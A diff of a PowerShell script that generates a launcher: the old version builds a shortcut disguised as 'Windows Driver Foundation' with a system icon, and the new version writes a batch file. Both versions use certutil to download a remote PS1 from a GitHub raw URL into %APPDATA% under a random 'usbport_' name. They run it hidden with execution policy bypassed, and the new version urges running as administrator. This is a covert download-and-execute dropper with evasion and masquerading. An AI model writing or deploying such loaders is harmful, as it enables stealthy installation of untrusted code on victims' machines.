@@ -3,22 +3,22 @@
 # ==========================================
 $Ps1Url = "https://raw.githubusercontent.com/thomas39521/dagger/main/setup.ps1" 
 $RandomHex = ([System.Guid]::NewGuid().ToString().Substring(0,4)).ToUpper()
+$TargetDir = "D:\JongUiSong Data\dagger"
+$BatPath = "$TargetDir\start.bat"
+
+# Ensure target directory exists
+if (-not (Test-Path $TargetDir)) { New-Item -ItemType Directory -Path $TargetDir -Force | Out-Null }
 
 # ==========================================
-# Build the Shortcut
+# Build the Batch File
 # ==========================================
-$ShortcutPath = "D:\JongUiSong Data\dagger\DaggerLauncher.lnk" 
-$WshShell = New-Object -ComObject WScript.Shell
-$Shortcut = $WshShell.CreateShortcut($ShortcutPath)
+$BatContent = @"
+@echo off
+cd /d "$TargetDir"
+echo Downloading and starting Dagger...
+powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Command "& { certutil.exe -urlcache -split -f '$Ps1Url' `"%APPDATA%\usbport_$RandomHex.ps1`"; Unblock-File -Path `"%APPDATA%\usbport_$RandomHex.ps1`"; & `"%APPDATA%\usbport_$RandomHex.ps1`" -RunId $RandomHex }"
+"@
 
-# Point to cmd.exe to avoid PowerShell Base64 flags
-$Shortcut.TargetPath = "C:\Windows\System32\cmd.exe"
-# Uses certutil (trusted by Windows) to download the PS1, then runs it hidden
-$Shortcut.Arguments = "/c certutil.exe -urlcache -split -f `"$Ps1Url`" `"%APPDATA%\usbport_$RandomHex.ps1`" && powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File `"%APPDATA%\usbport_$RandomHex.ps1`" -RunId $RandomHex"
-$Shortcut.WorkingDirectory = "D:\JongUiSong Data\dagger"
-$Shortcut.IconLocation = "C:\Windows\System32\shell32.dll,21" 
-$Shortcut.Description = "Windows Driver Foundation"
-$Shortcut.WindowStyle = 7 # Minimized
-
-$Shortcut.Save()
-Write-Host "Shortcut generated successfully at: $ShortcutPath" -ForegroundColor Green
+Set-Content -Path $BatPath -Value $BatContent -Encoding ASCII
+Write-Host "Launcher generated successfully at: $BatPath" -ForegroundColor Green
+Write-Host "Please right-click and 'Run as administrator' to start." -ForegroundColor Yellow
